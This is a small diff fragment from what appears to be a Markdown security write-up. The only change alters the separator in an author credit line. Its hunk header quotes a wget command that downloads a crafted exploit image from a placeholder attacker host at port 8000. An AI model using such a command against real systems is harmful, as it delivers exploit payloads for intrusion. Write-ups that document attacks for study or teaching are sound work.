@@ -45,6 +45,6 @@ wget http://ATTACKER-IP:8000/exploit_modified.jpg -O crafted.jpg
 
 <div align="center">
 
-**Author / Gresa Hisa**
+**Author | Gresa Hisa**
 
 </div>
